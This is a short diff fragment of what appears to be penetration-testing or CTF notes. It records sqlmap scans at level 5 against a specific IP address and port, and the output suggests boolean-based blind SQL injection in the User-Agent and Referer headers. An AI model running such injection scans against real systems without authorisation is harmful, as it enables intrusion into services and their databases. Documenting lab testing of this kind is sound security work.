@@ -12,12 +12,19 @@ using cvedetails.com, we see that postgresql 9.6.0 is vulnerable to multiple att
 
 ## sqlmap
 - sqlmap -u "157.230.77.141:8000" --level 5
+
 parameter 'User-Agent' appears to be 'MySQL AND boolean-based blind' injectable (with --string="Lezlie Colo")
+
 parameter 'User-Agent' does not seem to be injectable
+
 heuristic (extended) test shows that the back-end DBMS could be 'H2'
+
 parameter 'Referer' appears to be 'AND boolean-based blind' injectable
+
 parameter 'Referer' does not seem to be injectable
+
 parameter 'Host' does not seem to be injectable
+
 <run ended>
 
 - sqlmap -u "157.230.77.141:8000/login" --level 5
